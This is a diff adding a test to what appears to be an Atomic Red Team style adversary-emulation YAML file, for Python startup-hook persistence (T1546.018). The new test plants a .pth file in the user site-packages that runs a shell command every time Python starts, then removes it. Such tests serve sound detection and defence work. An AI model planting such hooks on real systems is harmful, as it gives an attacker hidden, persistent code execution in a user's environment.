@@ -203,3 +203,24 @@ atomic_tests:
         if [ -e "$USER_PACKAGES"/usercustomize* ]; then echo "[+] Successful remove $USER_PACKAGES/usercustomize.py\n" $(rm -rf "$USER_PACKAGES"/usercustomize*); else echo "usercustomize.py not found under $USER_PACKAGES"; fi
         rm -rf /tmp/poc.txt
         echo "[+] Successful remove poc.txt under /tmp"
+  - name: Python startup hook in the user site-packages
+    description: |
+      Creates a .pth file in the per-user site-packages directory (~/.local/lib/pythonX.Y/site-packages), which Python executes at every start of the interpreter by that user.
+
+      Upon successful execution: The output of `id`, run by the .pth file when Python starts, is printed.
+
+      References:
+      - https://docs.python.org/3/library/site.html
+    supported_platforms:
+    - linux
+    executor:
+      command: |
+        SITE=$(python3 -c 'import site; print(site.getusersitepackages())')
+        mkdir -p "$SITE"
+        echo 'import os; os.system("id > /tmp/T1546.018_pth.out")' > "$SITE/T1546.018_hook.pth"
+        python3 -c 'pass'
+        cat /tmp/T1546.018_pth.out
+      cleanup_command: |
+        rm -f "$(python3 -c 'import site; print(site.getusersitepackages())')/T1546.018_hook.pth" /tmp/T1546.018_pth.out
+      name: sh
+      elevation_required: false
